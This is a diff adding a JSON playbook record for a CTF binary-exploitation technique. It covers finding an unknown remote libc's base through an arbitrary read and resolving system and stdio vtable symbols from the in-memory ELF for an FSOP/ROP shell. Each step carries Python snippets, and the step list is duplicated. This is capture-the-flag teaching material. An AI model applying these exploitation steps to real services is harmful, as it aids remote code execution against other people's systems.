@@ -1,0 +1,504 @@
+{
+  "schema_version": "2.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [],
+  "related_techniques": [],
+  "required_evidence": [
+    {
+      "kind": "leak",
+      "description": "A libc pointer leak (for example unsorted-bin fd/bk)",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "read-primitive",
+      "description": "An arbitrary read callback over the live service",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "symbols",
+      "description": "Resolved system and _IO_wfile_jumps/_IO_2_1_stdout_ for the live build",
+      "required": true,
+      "source": ""
+    }
+  ],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [],
+    "artifacts": [],
+    "confidence": ""
+  },
+  "failure_modes": [],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 10,
+    "max_minutes": 45,
+    "notes": "Mostly binary-search round trips plus dynsym reads."
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [],
+  "id": "pwn-unknown-libc-inmemory-elf-resolution",
+  "technique_id": "TECH-CACF8FDDF9890587",
+  "name": "Unknown remote libc: base discovery and in-memory ELF symbol resolution",
+  "category": "pwn",
+  "schema_category": "",
+  "subcategory": "libc_fingerprinting",
+  "platform": "glibc, remote pwn with arbitrary read",
+  "difficulty": "medium",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "ELF",
+    "glibc",
+    "dynamic linker",
+    "ASLR"
+  ],
+  "description": "After leaking any libc pointer (for example from an unsorted bin), locate the libc load base without a matching libc file by testing page mappings through the arbitrary read primitive and binary-searching the lowest mapped page of the contiguous region containing the leak. Verify ELF magic, parse the in-memory ELF header and program headers, read PT_DYNAMIC, then resolve DT_SYMTAB/DT_STRTAB and match exported symbol names. This recovers system, _IO_wfile_jumps, _IO_2_1_stdout_ and similar targets for the exact remote build, avoiding wrong local-libc offsets.",
+  "concept": "Resolve exact libc symbol addresses on an unknown remote build using only an arbitrary read and a libc pointer leak.",
+  "objective": "Resolve exact libc symbol addresses on an unknown remote build using only an arbitrary read and a libc pointer leak.",
+  "prerequisites": [
+    "ELF base and program headers located."
+  ],
+  "indicators": [
+    "Remote libc build/version is unknown or differs from the local one",
+    "A libc pointer leak is available",
+    "An arbitrary read primitive is available",
+    "Offsets from the local libc crash or do not match the leak low bits",
+    "Need system/vtable/stdio symbols for FSOP or ROP"
+  ],
+  "flag_method": {
+    "method": "Use the resolved libc symbols to build FSOP/ROP and read the flag with a shell.",
+    "location": "Remote flag file",
+    "format": "PREFIX{placeholder_body}"
+  },
+  "lessons_learned": [
+    "A page-mapping probe through an arbitrary read turns libc base discovery into a ~12-step binary search.",
+    "Do not trust local libc offsets on a remote service; resolve the exact build from its mapped ELF.",
+    "The base is page-aligned; the leak low bits constrain the unknown main_arena offset mod 0x1000.",
+    "Most libc builds export system and the _IO_*_jumps vtables; internal symbols such as main_arena are not in dynsym.",
+    "If ld.so or another library is adjacent below libc, verify ELF magic and required symbols, then scan upward.",
+    "A tcache_get-based arbitrary read crashes on r--p pages because it writes e->key=0 into the target; use a write(1,target,len)-backed menu read for page probing and for reading ELF headers.",
+    "Read the GNU build-id note first: an exact package match (for example Arch glibc 2.44 build-id d320029ad1a23be2f4bce117fd321cbd23a2014b) provides verified symbols and gadgets without guessing patch-level offsets.",
+    "The unsorted-bin fd low-12 fingerprint is only a weak version hint; a different build can preserve main_arena+0x60's low bits while shifting the whole libc by pages."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-12-04"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "tested",
+    "tested": true,
+    "notes": "AICA apsara-dance (2026-12-04): remote Arch glibc 2.44 build-id d320029ad1a23be2f4bce117fd321cbd23a2014b identified via page probe and PT_NOTE, then matched to a local Arch package for exact offsets.",
+    "evidence": "libc base found by probing pages with a write()-backed rehearse; build-id matched Arch glibc 2.44; flag read by ORW chain.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-05T02:56:21.833311+00:00"
+  },
+  "validation_status": "partially_verified",
+  "validation_notes": "Used on AICA 'Tonle Reversal' (2026-12-04) against an unknown remote glibc: base found by mapped-page binary search, exported symbols resolved from the in-memory dynsym, then FSOP produced a shell. One remote build only. Leak delta to base 0x219ac8; resolved _IO_2_1_stdout_, _IO_wfile_jumps and system from dynsym; transcript at /tmp/opencode/tonle/exp/remote_solve.log; no live flag stored here.",
+  "when": {
+    "signals": [
+      "main_arena leak but no libc file",
+      "remote libc patch version unknown",
+      "local one-gadget offsets fail",
+      "FSOP symbols are resolved dynamically from memory"
+    ],
+    "services": [],
+    "os": "",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "mapping-test",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Build a mapped-page test",
+      "action": "Use the arbitrary read to read exactly 4 bytes at a page-aligned address. A mapped page returns 4 bytes; an unmapped page causes write() to fault and return no data. In a menu client, distinguish 4 data bytes plus the trailing newline from only the newline. If the arbitrary read is implemented by tcache_get or any primitive that writes metadata (for example e->key = 0 at target+8), it will SIGSEGV on r--p ELF headers. Prefer a read callback that only calls write(1, target, len): write() returns short data on unmapped pages and works on read-only pages.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "def mapped(addr):\n    set_rw(addr, 4)\n    out = survey_raw(arb_gauge)   # bytes before the next menu marker\n    return len(out) >= 5          # 4 data bytes + newline",
+      "language": "python",
+      "tool": "",
+      "expected": "True for the leaked page, False several megabytes below it.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use a menu 'print' command backed by write(2) instead of an allocator-based read. Confirm mapped = len(data) >= requested; unmapped = short/empty data.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "binary-search-base",
+      "order": 2,
+      "phase": "analysis",
+      "title": "Binary-search the lowest mapped page",
+      "action": "Start with hi = leak & ~0xfff (mapped) and expand lo downward until mapped(lo) is false. Binary-search page-aligned midpoints: mapped(mid) moves hi down, unmapped moves lo up. The final hi is the first mapped page of the contiguous region containing the leak, normally the libc base. Verify b'\\x7fELF' at hi.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "hi = leak & ~0xfff\nspan = 0x400000\nwhile mapped(hi - span): span *= 2\nlo = hi - span\nwhile lo + 0x1000 < hi:\n    mid = ((lo + hi)//2) & ~0xfff\n    if mapped(mid): hi = mid\n    else: lo = mid\nbase = hi\nassert read(base, 4) == b'\\x7fELF'",
+      "language": "python",
+      "tool": "",
+      "expected": "ELF magic at the discovered base and base < leak.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If a neighboring library is mapped directly below libc, the search may return its base; parse that ELF and if system/_IO_wfile_jumps are missing, scan upward page by page for the next ELF magic.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "parse-program-headers",
+      "order": 3,
+      "phase": "analysis",
+      "title": "Parse the in-memory ELF header and program headers",
+      "action": "Read 0x40 bytes at the base. e_phoff is a u64 at 0x20, e_phentsize a u16 at 0x36 and e_phnum a u16 at 0x38. Read the phdr table and collect PT_LOAD (p_type=1) and PT_DYNAMIC (p_type=2). For each phdr: p_flags at 0x4, p_vaddr at 0x10, p_filesz at 0x20, p_memsz at 0x28.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "python3 - <<'PY'\nimport struct\nhdr=read(base,0x40)\nphoff=struct.unpack('<Q',hdr[0x20:0x28])[0]\nphentsize=struct.unpack('<H',hdr[0x36:0x38])[0]\nphnum=struct.unpack('<H',hdr[0x38:0x3a])[0]\nph=read(base+phoff,phnum*phentsize)\nPY",
+      "commands": [
+        {
+          "shell": "python3 - <<'PY'\nimport struct\nhdr=read(base,0x40)\nphoff=struct.unpack('<Q',hdr[0x20:0x28])[0]\nphentsize=struct.unpack('<H',hdr[0x36:0x38])[0]\nphnum=struct.unpack('<H',hdr[0x38:0x3a])[0]\nph=read(base+phoff,phnum*phentsize)\nPY",
+          "description": "",
+          "expected": "At least one PT_LOAD and one PT_DYNAMIC are found."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "At least one PT_LOAD and one PT_DYNAMIC are found.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Check endianness and e_ident; glibc x86-64 is little-endian ELF64.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "build-id-match",
+      "order": 4,
+      "phase": "analysis",
+      "title": "Read the GNU build-id and match the exact build",
+      "action": "Read the PT_NOTE p_vaddr and parse Elf64_Nhdr entries. The NT_GNU_BUILD_ID (type 3) descriptor is 20 bytes. Match it against distro packages, a local image, or debuginfod (https://debuginfod.debian.net/buildid/<id>/executable). A matching local libc is the fastest route to exact gadgets and symbol offsets; a build-id match is stronger evidence than a lucky main_arena low-12 fingerprint.",
+      "purpose": "Avoid wrong patch-level offsets when a same-series libc has shifted data/code.",
+      "precondition": "ELF base and program headers located.",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "note=read(base+note_vaddr, note_filesz)\nnamesz,descsz,ntype=struct.unpack('<III',note[:12])\nassert note[12:16]==b'GNU\\x00' and ntype==3\nbuild_id=note[16:16+descsz].hex()",
+      "language": "python",
+      "tool": "",
+      "expected": "A 20-byte build-id; an exact local package/debuginfod match.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If no package matches, dump the PT_LOAD ranges and parse dynsym in memory.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "read-dynamic",
+      "order": 5,
+      "phase": "analysis",
+      "title": "Read PT_DYNAMIC and locate strtab/symtab",
+      "action": "Read the dynamic array at base+p_vaddr of PT_DYNAMIC. Each entry is 16 bytes: d_tag (u64) and d_val (u64), ending at DT_NULL. Collect DT_STRTAB=5, DT_SYMTAB=6, DT_STRSZ=10 and DT_SYMENT=11. Dynamic pointers may be link-time virtual addresses or already relocated; treat a value smaller than base as base+value.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "d = read(base + dyn_vaddr, dyn_filesz)\nfor off in range(0, len(d), 16):\n    tag, val = struct.unpack('<QQ', d[off:off+16])\n    if tag == 0: break\n    ent[tag] = val\nstrtab = base + ent[5] if ent[5] < base else ent[5]\nsymtab = base + ent[6] if ent[6] < base else ent[6]",
+      "language": "python",
+      "tool": "",
+      "expected": "strtab and symtab point into a PT_LOAD file-backed range.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If values look like absolute addresses, use them directly; if they are zero, the dynamic table may be in a different PT_LOAD.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "resolve-symbols",
+      "order": 6,
+      "phase": "exploitation",
+      "title": "Bulk-read dynsym/dynstr and match exported names",
+      "action": "Read DT_STRSZ bytes at strtab and a generous chunk of dynsym clamped to its containing PT_LOAD filesz. Each Elf64_Sym is 24 bytes: st_name u32 at 0, st_value u64 at +8. Look up the NUL-terminated name at strtab+st_name and match the wanted exports. The final address is base + st_value.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "names = {b'system', b'_IO_wfile_jumps', b'_IO_2_1_stdout_', b'_IO_list_all'}\nstrbuf = read(strtab, min(strsz, 0x40000))\nsyms = read(symtab, sym_clamped_size)\nfor i in range(len(syms)//24):\n    o=i*24; nameoff=struct.unpack('<I',syms[o:o+4])[0]\n    if not nameoff or nameoff >= len(strbuf): continue\n    name=strbuf[nameoff:strbuf.find(b'\\0',nameoff)]\n    if name in names: found[name]=base+struct.unpack('<Q',syms[o+8:o+16])[0]",
+      "language": "python",
+      "tool": "",
+      "expected": "system, _IO_wfile_jumps and _IO_2_1_stdout_ resolve inside plausible libc segments.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If GNU_HASH-only and the bulk range misses symbols, parse DT_GNU_HASH to compute the symbol count, or use the hash lookup. main_arena is internal and usually absent from dynsym; use the original leak for the base delta instead.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "sanity-check",
+      "order": 7,
+      "phase": "verification",
+      "title": "Sanity-check resolved targets",
+      "action": "Read the first bytes at system and confirm a normal function prologue; confirm _IO_wfile_jumps lies in a data/RELRO range and _IO_2_1_stdout_ in a writable data range. Then use these addresses in the downstream chain.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "Plausible bytes and segment permissions for every resolved symbol.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If a symbol looks wrong, re-check the d_ptr relocation rule and the symtab entry size (DT_SYMENT, normally 24).",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "mapping-test",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Build a mapped-page test",
+      "action": "Use the arbitrary read to read exactly 4 bytes at a page-aligned address. A mapped page returns 4 bytes; an unmapped page causes write() to fault and return no data. In a menu client, distinguish 4 data bytes plus the trailing newline from only the newline. If the arbitrary read is implemented by tcache_get or any primitive that writes metadata (for example e->key = 0 at target+8), it will SIGSEGV on r--p ELF headers. Prefer a read callback that only calls write(1, target, len): write() returns short data on unmapped pages and works on read-only pages.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "def mapped(addr):\n    set_rw(addr, 4)\n    out = survey_raw(arb_gauge)   # bytes before the next menu marker\n    return len(out) >= 5          # 4 data bytes + newline",
+      "language": "python",
+      "tool": "",
+      "expected": "True for the leaked page, False several megabytes below it.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use a menu 'print' command backed by write(2) instead of an allocator-based read. Confirm mapped = len(data) >= requested; unmapped = short/empty data.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "binary-search-base",
+      "order": 2,
+      "phase": "analysis",
+      "title": "Binary-search the lowest mapped page",
+      "action": "Start with hi = leak & ~0xfff (mapped) and expand lo downward until mapped(lo) is false. Binary-search page-aligned midpoints: mapped(mid) moves hi down, unmapped moves lo up. The final hi is the first mapped page of the contiguous region containing the leak, normally the libc base. Verify b'\\x7fELF' at hi.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "hi = leak & ~0xfff\nspan = 0x400000\nwhile mapped(hi - span): span *= 2\nlo = hi - span\nwhile lo + 0x1000 < hi:\n    mid = ((lo + hi)//2) & ~0xfff\n    if mapped(mid): hi = mid\n    else: lo = mid\nbase = hi\nassert read(base, 4) == b'\\x7fELF'",
+      "language": "python",
+      "tool": "",
+      "expected": "ELF magic at the discovered base and base < leak.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If a neighboring library is mapped directly below libc, the search may return its base; parse that ELF and if system/_IO_wfile_jumps are missing, scan upward page by page for the next ELF magic.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "parse-program-headers",
+      "order": 3,
+      "phase": "analysis",
+      "title": "Parse the in-memory ELF header and program headers",
+      "action": "Read 0x40 bytes at the base. e_phoff is a u64 at 0x20, e_phentsize a u16 at 0x36 and e_phnum a u16 at 0x38. Read the phdr table and collect PT_LOAD (p_type=1) and PT_DYNAMIC (p_type=2). For each phdr: p_flags at 0x4, p_vaddr at 0x10, p_filesz at 0x20, p_memsz at 0x28.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "python3 - <<'PY'\nimport struct\nhdr=read(base,0x40)\nphoff=struct.unpack('<Q',hdr[0x20:0x28])[0]\nphentsize=struct.unpack('<H',hdr[0x36:0x38])[0]\nphnum=struct.unpack('<H',hdr[0x38:0x3a])[0]\nph=read(base+phoff,phnum*phentsize)\nPY",
+      "commands": [
+        {
+          "shell": "python3 - <<'PY'\nimport struct\nhdr=read(base,0x40)\nphoff=struct.unpack('<Q',hdr[0x20:0x28])[0]\nphentsize=struct.unpack('<H',hdr[0x36:0x38])[0]\nphnum=struct.unpack('<H',hdr[0x38:0x3a])[0]\nph=read(base+phoff,phnum*phentsize)\nPY",
+          "description": "",
+          "expected": "At least one PT_LOAD and one PT_DYNAMIC are found."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "At least one PT_LOAD and one PT_DYNAMIC are found.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Check endianness and e_ident; glibc x86-64 is little-endian ELF64.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "build-id-match",
+      "order": 4,
+      "phase": "analysis",
+      "title": "Read the GNU build-id and match the exact build",
+      "action": "Read the PT_NOTE p_vaddr and parse Elf64_Nhdr entries. The NT_GNU_BUILD_ID (type 3) descriptor is 20 bytes. Match it against distro packages, a local image, or debuginfod (https://debuginfod.debian.net/buildid/<id>/executable). A matching local libc is the fastest route to exact gadgets and symbol offsets; a build-id match is stronger evidence than a lucky main_arena low-12 fingerprint.",
+      "purpose": "Avoid wrong patch-level offsets when a same-series libc has shifted data/code.",
+      "precondition": "ELF base and program headers located.",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "note=read(base+note_vaddr, note_filesz)\nnamesz,descsz,ntype=struct.unpack('<III',note[:12])\nassert note[12:16]==b'GNU\\x00' and ntype==3\nbuild_id=note[16:16+descsz].hex()",
+      "language": "python",
+      "tool": "",
+      "expected": "A 20-byte build-id; an exact local package/debuginfod match.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If no package matches, dump the PT_LOAD ranges and parse dynsym in memory.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "read-dynamic",
+      "order": 5,
+      "phase": "analysis",
+      "title": "Read PT_DYNAMIC and locate strtab/symtab",
+      "action": "Read the dynamic array at base+p_vaddr of PT_DYNAMIC. Each entry is 16 bytes: d_tag (u64) and d_val (u64), ending at DT_NULL. Collect DT_STRTAB=5, DT_SYMTAB=6, DT_STRSZ=10 and DT_SYMENT=11. Dynamic pointers may be link-time virtual addresses or already relocated; treat a value smaller than base as base+value.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "d = read(base + dyn_vaddr, dyn_filesz)\nfor off in range(0, len(d), 16):\n    tag, val = struct.unpack('<QQ', d[off:off+16])\n    if tag == 0: break\n    ent[tag] = val\nstrtab = base + ent[5] if ent[5] < base else ent[5]\nsymtab = base + ent[6] if ent[6] < base else ent[6]",
+      "language": "python",
+      "tool": "",
+      "expected": "strtab and symtab point into a PT_LOAD file-backed range.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If values look like absolute addresses, use them directly; if they are zero, the dynamic table may be in a different PT_LOAD.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "resolve-symbols",
+      "order": 6,
+      "phase": "exploitation",
+      "title": "Bulk-read dynsym/dynstr and match exported names",
+      "action": "Read DT_STRSZ bytes at strtab and a generous chunk of dynsym clamped to its containing PT_LOAD filesz. Each Elf64_Sym is 24 bytes: st_name u32 at 0, st_value u64 at +8. Look up the NUL-terminated name at strtab+st_name and match the wanted exports. The final address is base + st_value.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "names = {b'system', b'_IO_wfile_jumps', b'_IO_2_1_stdout_', b'_IO_list_all'}\nstrbuf = read(strtab, min(strsz, 0x40000))\nsyms = read(symtab, sym_clamped_size)\nfor i in range(len(syms)//24):\n    o=i*24; nameoff=struct.unpack('<I',syms[o:o+4])[0]\n    if not nameoff or nameoff >= len(strbuf): continue\n    name=strbuf[nameoff:strbuf.find(b'\\0',nameoff)]\n    if name in names: found[name]=base+struct.unpack('<Q',syms[o+8:o+16])[0]",
+      "language": "python",
+      "tool": "",
+      "expected": "system, _IO_wfile_jumps and _IO_2_1_stdout_ resolve inside plausible libc segments.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If GNU_HASH-only and the bulk range misses symbols, parse DT_GNU_HASH to compute the symbol count, or use the hash lookup. main_arena is internal and usually absent from dynsym; use the original leak for the base delta instead.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "sanity-check",
+      "order": 7,
+      "phase": "verification",
+      "title": "Sanity-check resolved targets",
+      "action": "Read the first bytes at system and confirm a normal function prologue; confirm _IO_wfile_jumps lies in a data/RELRO range and _IO_2_1_stdout_ in a writable data range. Then use these addresses in the downstream chain.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "Plausible bytes and segment permissions for every resolved symbol.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If a symbol looks wrong, re-check the d_ptr relocation rule and the symtab entry size (DT_SYMENT, normally 24).",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python3",
+    "any arbitrary-read primitive"
+  ],
+  "playbook_type": "technique",
+  "success_count": 2,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-04T07:20:18.336305+00:00",
+  "updated_at": "2026-12-05T02:56:27.075817+00:00"
+}
